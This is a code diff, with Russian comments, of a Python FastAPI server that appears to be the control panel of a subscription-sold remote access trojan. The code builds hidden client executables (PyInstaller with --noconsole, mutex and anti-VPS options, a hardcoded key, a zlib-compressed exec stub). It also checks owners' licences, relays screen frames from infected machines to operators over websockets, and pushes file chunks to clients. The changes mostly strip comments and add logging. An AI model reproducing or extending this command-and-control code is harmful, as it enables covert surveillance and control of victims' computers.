@@ -15,7 +15,7 @@ clients = {}
 admin_connections = {}
 active_users = set()
 
-# FIX: очередь бинарников для каждого админа — не копим в памяти, дропаем старые кадры
+# Очередь бинарников для каждого админа
 _admin_bin_queues = {}
 _admin_bin_tasks = {}
 
@@ -248,7 +248,6 @@ async def upload_chunk(request: Request, client_id: str = Form(...), file_id: st
     session = await validate_session(request.cookies.get("session_token"))
     if not session or client_id not in clients: return {"error": "client offline"}
     chunk_data = await chunk.read()
-    # FIX: лимит на чанк, чтобы не уронить сервер
     if len(chunk_data) > 5 * 1024 * 1024:
         return {"error": "chunk too large (max 5MB)"}
     header = {"file": {"file_id": file_id, "filename": filename, "chunk_index": chunk_index, "total_chunks": total_chunks, "path": path, "size": len(chunk_data)}}
@@ -287,7 +286,8 @@ async def build_exe(request: Request, name: str = Form("client"), mutex: str = F
     except FileNotFoundError: return JSONResponse({"error": "client2.py not found"}, status_code=500)
 
     token = secrets.token_urlsafe(24)
-    client_id = f"{safe_name}_{secrets.token_hex(3)}"
+    # ФИКС: приводим client_id к нижнему регистру СРАЗУ при создании
+    client_id = f"{safe_name.lower()}_{secrets.token_hex(3)}"
 
     config = {"owner": owner, "server": base_url, "token": token, "client_id": client_id, "mutex": mutex, "antivps": antivps}
     key = "Nikt0Key"
@@ -299,6 +299,8 @@ async def build_exe(request: Request, name: str = Form("client"), mutex: str = F
     def _reg():
         db.collection("client_tokens").document(client_id).set({"token": token, "owner": owner, "name": client_id, "shared_with": []})
     await _to_thread(_reg)
+    
+    print(f"[BUILD] Created client {client_id} for owner {owner}", flush=True)
 
     if build_type == "py" or stub == "python":
         compressed = zlib.compress(final_payload.encode())
@@ -328,7 +330,6 @@ exec(zlib.decompress(raw).decode())
             with open(script_path, "w", encoding="utf-8") as f:
                 f.write(final_payload)
 
-            # FIX: добавлены --collect-all PIL и --hidden-import PIL.* чтобы скример не падал в "БУ"
             cmd = [
                 sys.executable, "-m", "PyInstaller",
                 "--noconfirm", "--onefile", "--noconsole",
@@ -368,7 +369,6 @@ exec(zlib.decompress(raw).decode())
 
 _notify_lock = asyncio.Lock()
 _notify_pending = False
-_last_clients_hash = None  # FIX: не спамим одинаковым списком клиентов
 
 async def _notify_worker():
     global _notify_pending
@@ -380,7 +380,6 @@ async def _notify_worker():
         await _do_notify()
 
 async def _do_notify():
-    global _last_clients_hash
     if not admin_connections: return
     snapshot = list(clients.items())
     for ws, sess in list(admin_connections.items()):
@@ -394,9 +393,6 @@ async def _do_notify():
                         "owner": c.get("owner", "Unknown"),
                         "status": "online"
                     })
-            h = hash(json.dumps(clist, sort_keys=True))
-            if h == _last_clients_hash: continue
-            _last_clients_hash = h
             await ws.send_text(json.dumps({"type": "clients", "clients": clist}))
         except Exception:
             pass
@@ -405,7 +401,6 @@ async def notify_clients():
     global _notify_pending
     async with _notify_lock: _notify_pending = True
 
-# FIX: правильная рассылка — только owner и те, кому расшарен конкретный клиент
 async def _broadcast_admin(payload: str, owner: str, shared_with: list = None):
     shared_with = shared_with or []
     for ws, sess in list(admin_connections.items()):
@@ -414,7 +409,6 @@ async def _broadcast_admin(payload: str, owner: str, shared_with: list = None):
             try: await ws.send_text(payload)
             except: pass
 
-# --- FIX: ОЧЕРЕДЬ БИНАРНИКОВ АДМИНА (BACKPRESSURE) ---
 def _ensure_admin_queue(ws):
     if ws not in _admin_bin_queues:
         _admin_bin_queues[ws] = asyncio.Queue(maxsize=30)
@@ -441,7 +435,7 @@ def _push_admin_bin(ws, data):
     q = _admin_bin_queues.get(ws)
     if not q: return
     if q.full():
-        try: q.get_nowait()  # дропаем старый кадр
+        try: q.get_nowait()
         except: pass
     try: q.put_nowait(data)
     except: pass
@@ -450,14 +444,6 @@ def _cleanup_admin(ws):
     t = _admin_bin_tasks.pop(ws, None)
     if t: t.cancel()
     _admin_bin_queues.pop(ws, None)
-
-def owner_shared_users(owner):
-    # FIX: возвращает только тех, кому реально расшарен хотя бы один клиент owner
-    shared = set()
-    for cid, c in clients.items():
-        if c.get("owner") == owner:
-            shared.update(c.get("shared_with", []))
-    return list(shared)
 
 @app.websocket("/ws/admin")
 async def websocket_admin(websocket: WebSocket):
@@ -473,7 +459,8 @@ async def websocket_admin(websocket: WebSocket):
 
     username = session["username"]; active_users.add(username)
     admin_connections[websocket] = session
-    _ensure_admin_queue(websocket)  # FIX
+    _ensure_admin_queue(websocket)
+    print(f"[WS ADMIN] {username} connected", flush=True)
     try:
         await notify_clients()
         while True:
@@ -508,7 +495,8 @@ async def websocket_admin(websocket: WebSocket):
     except: pass
     finally:
         active_users.discard(username); admin_connections.pop(websocket, None)
-        _cleanup_admin(websocket)  # FIX
+        _cleanup_admin(websocket)
+        print(f"[WS ADMIN] {username} disconnected", flush=True)
 
 @app.websocket("/ws/client/{client_id}")
 async def websocket_client(websocket: WebSocket, client_id: str, token: str = ""):
@@ -519,32 +507,32 @@ async def websocket_client(websocket: WebSocket, client_id: str, token: str = ""
         try:
             doc = db.collection("client_tokens").document(key).get()
             if not doc.exists: 
-                print(f"[WS CLIENT] Client {key} not found in client_tokens")
+                print(f"[WS CLIENT] Client {key} NOT FOUND in client_tokens", flush=True)
                 return None
             info = doc.to_dict()
             owner = info.get("owner")
-            print(f"[WS CLIENT] Found {key}, owner={owner}")
+            print(f"[WS CLIENT] Found {key}, owner={owner}", flush=True)
             users = list(_w(db.collection("users"), "username", "==", owner).limit(1).stream())
             if not users: 
-                print(f"[WS CLIENT] Owner {owner} not found in users")
+                print(f"[WS CLIENT] Owner {owner} NOT FOUND in users", flush=True)
                 return None
             u = users[0].to_dict()
             if u.get("banned"): 
-                print(f"[WS CLIENT] Owner {owner} is banned")
+                print(f"[WS CLIENT] Owner {owner} is BANNED", flush=True)
                 return None
             if u.get("role") != "admin":
                 exp = _parse_iso(u.get("expires_at"))
                 if not exp or _now() > exp: 
-                    print(f"[WS CLIENT] Owner {owner} subscription expired or missing")
+                    print(f"[WS CLIENT] Owner {owner} subscription EXPIRED or MISSING", flush=True)
                     return None
             return info
         except Exception as e:
-            print(f"[WS CLIENT] Error checking license: {e}")
+            print(f"[WS CLIENT] Error checking license: {e}", flush=True)
             return None
 
     info = await _to_thread(_check_owner_license)
     if not info or not secrets.compare_digest(token, info.get("token", "")):
-        print(f"[WS CLIENT] Invalid token for {key}")
+        print(f"[WS CLIENT] Invalid token for {key}", flush=True)
         await websocket.close(code=4403); return
 
     clients[key] = {
@@ -554,9 +542,10 @@ async def websocket_client(websocket: WebSocket, client_id: str, token: str = ""
         "name": info.get("name", key),
         "shared_with": info.get("shared_with", [])
     }
+    print(f"[WS CLIENT] {key} CONNECTED successfully, owner={info.get('owner')}", flush=True)
     await notify_clients()
 
-    MAX_BIN = 2 * 1024 * 1024  # FIX: не больше 2 MB на кадр/чанк
+    MAX_BIN = 2 * 1024 * 1024
 
     try:
         while True:
@@ -569,7 +558,7 @@ async def websocket_client(websocket: WebSocket, client_id: str, token: str = ""
                     continue
                 for ws_admin, sess in list(admin_connections.items()):
                     if sess.get("username") == info.get("owner") or sess.get("username") in info.get("shared_with", []):
-                        _push_admin_bin(ws_admin, bin_data)  # FIX: через очередь
+                        _push_admin_bin(ws_admin, bin_data)
                 continue
 
             if not data.get("text"): continue
@@ -600,11 +589,12 @@ async def websocket_client(websocket: WebSocket, client_id: str, token: str = ""
                 }), info.get("owner"), info.get("shared_with", []))
 
     except Exception as e:
-        print(f"[WS CLIENT] Error in loop: {e}")
+        print(f"[WS CLIENT] Error in loop: {e}", flush=True)
     finally:
         cur = clients.get(key)
         if cur and cur["ws"] is websocket: clients.pop(key, None)
         await notify_clients()
+        print(f"[WS CLIENT] {key} disconnected", flush=True)
 
 @app.get("/{filename}")
 async def serve_static(filename: str):
